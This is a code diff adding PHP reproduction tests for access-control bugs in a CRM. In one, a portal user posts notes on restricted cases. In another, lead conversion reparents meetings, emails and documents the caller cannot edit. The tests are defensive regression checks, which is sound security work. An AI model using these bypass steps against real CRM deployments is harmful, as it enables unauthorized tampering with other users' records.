+    $portalCanStreamCase = $portalAcl->checkEntityStream($case);
+    $portalNoteSvc = $portalApp->getContainer()->getByClass(ServiceContainer::class)->get(Note::ENTITY_TYPE);
+
+    // Positive control: Portal user CAN post Note on Account (stream=account).
+    $portalAccountPostOk = false;
+    try {
+        $posRes = $portalNoteSvc->create((object) [
+            'type' => Note::TYPE_POST,
+            'parentType' => Account::ENTITY_TYPE,
+            'parentId' => $account->getId(),
+            'post' => 'BUG37_PORTAL_ALLOWED_ACCOUNT_POST',
+        ], CreateParams::create());
+        $portalAccountPostOk = $posRes->getEntity()->getId() !== '';
+    } catch (Throwable) {
+        $portalAccountPostOk = false;
+    }
+
+    // Exploit: Portal user posts Note on Case (stream=no).
+    $portalCaseBlocked = false;
+    $createdCaseNoteId = null;
+    try {
+        $expRes = $portalNoteSvc->create((object) [
+            'type' => Note::TYPE_POST,
+            'parentType' => CaseObj::ENTITY_TYPE,
+            'parentId' => $case->getId(),
+            'post' => 'BUG37_PORTAL_UNAUTHORIZED_CASE_POST',
+        ], CreateParams::create());
+        $createdCaseNoteId = $expRes->getEntity()->getId();
+    } catch (Forbidden) {
+        $portalCaseBlocked = true;
+    }
+
+    $stmtCount = $pdo->prepare(
+        "SELECT COUNT(*) FROM note WHERE parent_type = 'Case' AND parent_id = ? AND post = 'BUG37_PORTAL_UNAUTHORIZED_CASE_POST' AND deleted = 0"
+    );
+    $stmtCount->execute([$case->getId()]);
+    $persistedUnauthorizedCount = (int) $stmtCount->fetchColumn();
+
+    $controlsOk = $internalBlocked
+        && $portalCanStreamAccount
+        && !$portalCanStreamCase
+        && $portalAccountPostOk;
+
+    if (!$controlsOk) {
+        $status = 'ERROR';
+    } elseif (!$portalCaseBlocked || $persistedUnauthorizedCount > 0) {
+        $status = 'REPRODUCED';
+    } else {
+        $status = 'FIXED';
+    }
+
+    return [
+        'bugId' => BUG_37_ID,
+        'status' => $status,
+        'expected' => 'Internal stream=no user is blocked and Portal user can post on stream=account Account '
+            . '(positive controls), while Portal user posting Note on stream=no Case must throw Forbidden '
+            . 'with 0 rows persisted.',
+        'actual' => sprintf(
+            'controls(internalBlocked=%s, portalCanStreamAcc=%s, portalCanStreamCase=%s, portalAccPostOk=%s); '
+            . 'portalCasePost(blocked=%s, persistedCount=%d, createdId=%s).',
+            $internalBlocked ? 'YES' : 'NO',
+            $portalCanStreamAccount ? 'YES' : 'NO',
+            $portalCanStreamCase ? 'YES' : 'NO',
+            $portalAccountPostOk ? 'YES' : 'NO',
+            $portalCaseBlocked ? 'YES' : 'NO',
+            $persistedUnauthorizedCount,
+            $createdCaseNoteId ?? 'none',
+        ),
+        'evidence' => [
+            'internalBlocked' => $internalBlocked,
+            'portalCanStreamAccount' => $portalCanStreamAccount,
+            'portalCanStreamCase' => $portalCanStreamCase,
+            'portalAccountPostOk' => $portalAccountPostOk,
+            'portalCaseBlocked' => $portalCaseBlocked,
+            'persistedUnauthorizedCount' => $persistedUnauthorizedCount,
+            'createdCaseNoteId' => $createdCaseNoteId,
+        ],
+        'sourceFile' => $sourceFile,
+    ];
+}
+
+/**
+ * BUG-38: `Modules\Crm\Tools\Lead\ConvertService::processLinks()` and `getSelectedAccount()`
+ * reparent/mutate `read=no`/`edit=no` Meetings, Emails, Documents, and read-only Accounts
+ * with zero ACL checks — and silently hijack Meetings whose real parent is an unrelated Case
+ * merely because the Lead was listed in `Meeting.leads` attendees.
+ *
+ * All 5 defect vectors are decoupled into independent assertions so no single partial fix
+ * can mask another:
+ *   1. Unrelated-parent hijack on a caller-EDITABLE Meeting (`parent = Case`, Lead attendee only).
+ *   2. `edit=no` Meeting reparenting & `contact_meeting` mutation (`parent = Lead`, owned by other).
+ *   3. `read=no`/`edit=no` Email reparenting (`parent = Lead`, owned by other).
+ *   4. `read=no`/`edit=no` Document linking (`document_opportunity`, owned by other).
+ *   5. `edit=no` Account mutation via `account_document` linking a caller-EDITABLE Document.
+ *
+ * @return array<string, mixed>
+ */
+function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
+    Application $setupApp,
+    ApplicationParams $applicationParams,
+): array {
+    $sourceFile = BUG_SOURCE_FILES[BUG_38_ID];
+
+    /** @var EntityManager $em */
+    $em = $setupApp->getContainer()->getByClass(EntityManager::class);
+    $pdo = $em->getPDO();
+
+    $otherOwner = reproCreateRegularUserWithRole($setupApp, 'repro_bug38_other', 'Bug38Other!123', [
+        Meeting::ENTITY_TYPE => ['read' => 'all', 'edit' => 'all'],
+        Email::ENTITY_TYPE => ['read' => 'all', 'edit' => 'all'],
+        Document::ENTITY_TYPE => ['read' => 'all', 'edit' => 'all'],
+    ]);
+
+    $callerName = 'repro_bug38_caller';
+    $callerPass = 'Bug38Caller!123';
+    $caller = reproCreateRegularUserWithRole($setupApp, $callerName, $callerPass, [
+        Lead::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all'],
+        Contact::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all'],
+        Opportunity::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all'],
+        Account::ENTITY_TYPE => ['create' => 'no', 'read' => 'all', 'edit' => 'no'],
+        CaseObj::ENTITY_TYPE => ['read' => 'all', 'edit' => 'all'],
+        Meeting::ENTITY_TYPE => ['create' => 'yes', 'read' => 'own', 'edit' => 'own'],
+        Email::ENTITY_TYPE => ['read' => 'no', 'edit' => 'no'],
+        Document::ENTITY_TYPE => ['create' => 'yes', 'read' => 'own', 'edit' => 'own'],
+    ]);
+
+    $nowTs = time();
+    $unrelatedCase = $em->createEntity(CaseObj::ENTITY_TYPE, [
+        'name' => 'BUG38 Unrelated Executive Case',
+    ]);
+
+    // --- Lead A (converts to NEW editable Opportunity + NEW Contact, no read-only Account): ---
+    // Tests positive control AND decouples vectors 1..4 from getSelectedAccount().
+    $leadA = $em->createEntity(Lead::ENTITY_TYPE, [
+        'firstName' => 'Bug38',
+        'lastName' => 'LeadA',
+        'assignedUserId' => $caller->getId(),
+    ]);
+
+    // Positive control: caller-editable Meeting whose parent IS $leadA (MUST reparent to new Opportunity).
+    $ownLeadMeeting = $em->createEntity(Meeting::ENTITY_TYPE, [
+        'name' => 'BUG38 Caller Own Lead Meeting',
+        'status' => Meeting::STATUS_PLANNED,
+        'dateStart' => gmdate('Y-m-d H:i:s', $nowTs + 3600),
+        'dateEnd' => gmdate('Y-m-d H:i:s', $nowTs + 7200),
+        'parentType' => Lead::ENTITY_TYPE,
+        'parentId' => $leadA->getId(),
+        'leadsIds' => [$leadA->getId()],
+        'assignedUserId' => $caller->getId(),
+    ]);
+
+    // Vector 1: Caller-EDITABLE Meeting whose real parent is $unrelatedCase (Lead is attendee only).
+    $callerCaseMeeting = $em->createEntity(Meeting::ENTITY_TYPE, [
+        'name' => 'BUG38 Caller Own Case Meeting (Lead Attendee Only)',
+        'status' => Meeting::STATUS_PLANNED,
+        'dateStart' => gmdate('Y-m-d H:i:s', $nowTs + 3600),
+        'dateEnd' => gmdate('Y-m-d H:i:s', $nowTs + 7200),
+        'parentType' => CaseObj::ENTITY_TYPE,
+        'parentId' => $unrelatedCase->getId(),
+        'leadsIds' => [$leadA->getId()],
+        'assignedUserId' => $caller->getId(),
+    ]);
+
+    // Vector 2: edit=no Meeting owned by otherOwner whose parent is $leadA.
+    $otherLeadMeeting = $em->createEntity(Meeting::ENTITY_TYPE, [
+        'name' => 'BUG38 OtherOwner Lead Meeting',
+        'status' => Meeting::STATUS_PLANNED,
+        'dateStart' => gmdate('Y-m-d H:i:s', $nowTs + 3600),
+        'dateEnd' => gmdate('Y-m-d H:i:s', $nowTs + 7200),
+        'parentType' => Lead::ENTITY_TYPE,
+        'parentId' => $leadA->getId(),
+        'leadsIds' => [$leadA->getId()],
+        'assignedUserId' => $otherOwner->getId(),
+    ]);
+
+    // Vector 3: read=no / edit=no Email owned by otherOwner whose parent is $leadA.
+    $adminEmail = $em->createEntity(Email::ENTITY_TYPE, [
+        'name' => 'BUG38 Forbidden Admin Email',
+        'status' => Email::STATUS_ARCHIVED,
+        'parentType' => Lead::ENTITY_TYPE,
+        'parentId' => $leadA->getId(),
+        'assignedUserId' => $otherOwner->getId(),
+    ]);
+
+    // Vector 4: read=no / edit=no Document owned by otherOwner linked to $leadA.
+    $adminDoc = $em->createEntity(Document::ENTITY_TYPE, [
+        'name' => 'BUG38 Forbidden Admin Document',
+        'assignedUserId' => $otherOwner->getId(),
+    ]);
+    $em->getRDBRepositoryByClass(Lead::class)
+        ->getRelation($leadA, 'documents')
+        ->relate($adminDoc);
+
+    // --- Lead B (converts to Contact referencing edit=no Account): ---
+    // Vector 5: Caller-EDITABLE Document linked to $leadB MUST NOT be attached into account_document on edit=no Account.
+    $readOnlyAccount = $em->createEntity(Account::ENTITY_TYPE, [
+        'name' => 'BUG38 ReadOnly Account',
+    ]);
+    $leadB = $em->createEntity(Lead::ENTITY_TYPE, [
+        'firstName' => 'Bug38',
+        'lastName' => 'LeadB',
+        'assignedUserId' => $caller->getId(),
+    ]);
+    $callerDoc = $em->createEntity(Document::ENTITY_TYPE, [
+        'name' => 'BUG38 Caller Editable Document',
+        'assignedUserId' => $caller->getId(),
+    ]);
+    $em->getRDBRepositoryByClass(Lead::class)
+        ->getRelation($leadB, 'documents')
+        ->relate($callerDoc);
+
+    $callerApp = reproBootAuthenticatedApp($applicationParams, $callerName, $callerPass);
+    /** @var Acl $callerAcl */
+    $callerAcl = $callerApp->getContainer()->getByClass(Acl::class);
+    $aclSanityOk = !$callerAcl->checkEntityEdit($readOnlyAccount)
+        && $callerAcl->checkEntityEdit($ownLeadMeeting)
+        && $callerAcl->checkEntityEdit($callerCaseMeeting)
+        && !$callerAcl->checkEntityEdit($otherLeadMeeting)
+        && !$callerAcl->checkEntityRead($adminEmail)
+        && !$callerAcl->checkEntityRead($adminDoc)
+        && $callerAcl->checkEntityEdit($callerDoc);
+
+    /** @var LeadConvertService $convertService */
+    $convertService = $callerApp->getInjectableFactory()->create(LeadConvertService::class);
+
+    // Run Lead A conversion (editable Opportunity + Contact).
+    $convertedA = $convertService->convert(
+        $leadA->getId(),
+        LeadConvertValues::create()
+            ->with(Contact::ENTITY_TYPE, (object) [
+                'firstName' => 'Bug38',
+                'lastName' => 'ConvertedContactA',
+            ])
+            ->with(Opportunity::ENTITY_TYPE, (object) [
+                'name' => 'BUG38 Converted Opportunity A',
+                'amount' => 1000,
+                'amountCurrency' => 'USD',
+                'stage' => 'Prospecting',
+                'closeDate' => gmdate('Y-m-d', $nowTs + 86400 * 30),
+            ]),
+        new LeadConvertParams(true),
+    );
+    $newOppId = (string) ($convertedA->get('createdOpportunityId') ?? '');
+    $newContactAId = (string) ($convertedA->get('createdContactId') ?? '');
+
+    // Positive control: caller's own Lead-parented Meeting MUST reparent to $newOppId.
+    $stmtOwnMtg = $pdo->prepare('SELECT parent_type, parent_id FROM meeting WHERE id = ?');
+    $stmtOwnMtg->execute([$ownLeadMeeting->getId()]);
+    $ownMtgRow = $stmtOwnMtg->fetch(PDO::FETCH_ASSOC);
+    $ownMeetingReparentedOk = $newOppId !== ''
+        && is_array($ownMtgRow)
+        && ($ownMtgRow['parent_type'] ?? '') === Opportunity::ENTITY_TYPE
+        && ($ownMtgRow['parent_id'] ?? '') === $newOppId;
+
+    // Check Vector 1: caller's Case-parented Meeting MUST stay on Case:$unrelatedCase.
+    $stmtCaseMtg = $pdo->prepare('SELECT parent_type, parent_id FROM meeting WHERE id = ?');
+    $stmtCaseMtg->execute([$callerCaseMeeting->getId()]);
+    $caseMtgRow = $stmtCaseMtg->fetch(PDO::FETCH_ASSOC);
+    $caseMtgTypeAfter = is_array($caseMtgRow) ? (string) ($caseMtgRow['parent_type'] ?? '') : '';
+    $caseMtgIdAfter = is_array($caseMtgRow) ? (string) ($caseMtgRow['parent_id'] ?? '') : '';
+    $v1CaseMeetingHijacked = $caseMtgTypeAfter !== CaseObj::ENTITY_TYPE
+        || $caseMtgIdAfter !== $unrelatedCase->getId();
+
+    // Check Vector 2: edit=no Meeting MUST stay on Lead:$leadA AND not gain new Contact in contact_meeting.
+    $stmtOtherMtg = $pdo->prepare('SELECT parent_type, parent_id FROM meeting WHERE id = ?');
+    $stmtOtherMtg->execute([$otherLeadMeeting->getId()]);
+    $otherMtgRow = $stmtOtherMtg->fetch(PDO::FETCH_ASSOC);
+    $otherMtgReparented = !is_array($otherMtgRow)
+        || ($otherMtgRow['parent_type'] ?? '') !== Lead::ENTITY_TYPE
+        || ($otherMtgRow['parent_id'] ?? '') !== $leadA->getId();
+    $otherMtgContactLinked = false;
+    if ($newContactAId !== '') {
+        $stmtCm = $pdo->prepare(
+            'SELECT COUNT(*) FROM contact_meeting WHERE meeting_id = ? AND contact_id = ? AND deleted = 0'
+        );
+        $stmtCm->execute([$otherLeadMeeting->getId(), $newContactAId]);
+        $otherMtgContactLinked = (int) $stmtCm->fetchColumn() > 0;
+    }
+    $v2EditNoMeetingMutated = $otherMtgReparented || $otherMtgContactLinked;
+
+    // Check Vector 3: read/edit=no Email MUST stay on Lead:$leadA.
+    $stmtEmail = $pdo->prepare('SELECT parent_type, parent_id FROM email WHERE id = ?');
+    $stmtEmail->execute([$adminEmail->getId()]);
+    $emailRow = $stmtEmail->fetch(PDO::FETCH_ASSOC);
+    $v3EmailReparented = !is_array($emailRow)
+        || ($emailRow['parent_type'] ?? '') !== Lead::ENTITY_TYPE
+        || ($emailRow['parent_id'] ?? '') !== $leadA->getId();
+
+    // Check Vector 4: read/edit=no Document MUST NOT be linked to $newOppId in document_opportunity.
+    $v4AdminDocLinkedToOpp = false;
+    if ($newOppId !== '') {
+        $stmtDocOpp = $pdo->prepare(
+            'SELECT COUNT(*) FROM document_opportunity WHERE opportunity_id = ? AND document_id = ? AND deleted = 0'
+        );
+        $stmtDocOpp->execute([$newOppId, $adminDoc->getId()]);
+        $v4AdminDocLinkedToOpp = (int) $stmtDocOpp->fetchColumn() > 0;
+    }
+
+    // Run Lead B conversion (Contact referencing edit=no Account) — Vector 5.
+    $leadBThrewForbidden = false;
+    try {
+        $convertService->convert(
+            $leadB->getId(),
+            LeadConvertValues::create()->with(Contact::ENTITY_TYPE, (object) [
+                'firstName' => 'Bug38',
+                'lastName' => 'ConvertedContactB',
+                'accountId' => $readOnlyAccount->getId(),
+            ]),
+            new LeadConvertParams(true),
+        );
+    } catch (Forbidden) {
+        $leadBThrewForbidden = true;
+    }
+
+    $stmtAccDoc = $pdo->prepare(
+        'SELECT COUNT(*) FROM account_document WHERE account_id = ? AND document_id = ? AND deleted = 0'
+    );
+    $stmtAccDoc->execute([$readOnlyAccount->getId(), $callerDoc->getId()]);
+    $v5DocLinkedToRoAcc = (int) $stmtAccDoc->fetchColumn() > 0;
+
+    $controlsOk = $aclSanityOk && $ownMeetingReparentedOk;
+    $anyBypass = $v1CaseMeetingHijacked
+        || $v2EditNoMeetingMutated
+        || $v3EmailReparented
+        || $v4AdminDocLinkedToOpp
+        || $v5DocLinkedToRoAcc;
+
+    if (!$controlsOk) {
+        $status = 'ERROR';
+    } elseif ($anyBypass) {
+        $status = 'REPRODUCED';
+    } else {
+        $status = 'FIXED';
+    }
+
+    return [
+        'bugId' => BUG_38_ID,
+        'status' => $status,
+        'expected' => 'Converting Lead A reparents caller own Lead-parented Meeting (positive control), '
+            . 'while leaving caller Case-parented Meeting on its Case, leaving edit=no Meeting and '
+            . 'read/edit=no Email/Document untouched, and NOT linking caller Document to edit=no Account.',
+        'actual' => sprintf(
+            'controls(acl=%s, ownMtgReparented=%s); v1CaseMtgHijacked=%s(%s:%s), '
+            . 'v2EditNoMtg[reparent=%s, contactLinked=%s], v3EmailReparented=%s, '
+            . 'v4AdminDocLinkedOpp=%s, v5CallerDocLinkedRoAcc=%s(leadBForbidden=%s).',
+            $aclSanityOk ? 'YES' : 'NO',
+            $ownMeetingReparentedOk ? 'YES' : 'NO',
+            $v1CaseMeetingHijacked ? 'YES' : 'NO',
+            $caseMtgTypeAfter,
+            $caseMtgIdAfter,
+            $otherMtgReparented ? 'YES' : 'NO',
+            $otherMtgContactLinked ? 'YES' : 'NO',
+            $v3EmailReparented ? 'YES' : 'NO',
+            $v4AdminDocLinkedToOpp ? 'YES' : 'NO',
+            $v5DocLinkedToRoAcc ? 'YES' : 'NO',
+            $leadBThrewForbidden ? 'YES' : 'NO',
+        ),
+        'evidence' => [
+            'aclSanityOk' => $aclSanityOk,
+            'ownMeetingReparentedOk' => $ownMeetingReparentedOk,
+            'v1CaseMeetingHijacked' => $v1CaseMeetingHijacked,
+            'caseMtgTypeAfter' => $caseMtgTypeAfter,
+            'caseMtgIdAfter' => $caseMtgIdAfter,
+            'otherMtgReparented' => $otherMtgReparented,
+            'otherMtgContactLinked' => $otherMtgContactLinked,
+            'v2EditNoMeetingMutated' => $v2EditNoMeetingMutated,
+            'v3EmailReparented' => $v3EmailReparented,
+            'v4AdminDocLinkedToOpp' => $v4AdminDocLinkedToOpp,
+            'leadBThrewForbidden' => $leadBThrewForbidden,
+            'v5DocLinkedToRoAcc' => $v5DocLinkedToRoAcc,
+        ],
+        'sourceFile' => $sourceFile,
+    ];
+}
+
 $startedAt = hrtime(true);
 ob_start();
 
@@ -9898,6 +10875,22 @@ try {
             $applicationParams,
         ),
         BUG_34_ID => static fn (): array => runBug34FullTextAndGlobalSearchBypassFieldReadAcl(
+            $setupApp,
+            $applicationParams,
+        ),
+        BUG_35_ID => static fn (): array => runBug35UserStreamCrossUserAndOwnAclBypass(
+            $setupApp,
+            $applicationParams,
+        ),
+        BUG_36_ID => static fn (): array => runBug36GlobalStreamLeaksReadNoRelatedAndEmails(
+            $setupApp,
+            $applicationParams,
+        ),
+        BUG_37_ID => static fn (): array => runBug37PortalNoteCreateStreamNoBypass(
+            $setupApp,
+            $applicationParams,
+        ),
+        BUG_38_ID => static fn (): array => runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
             $setupApp,
             $applicationParams,
         ),
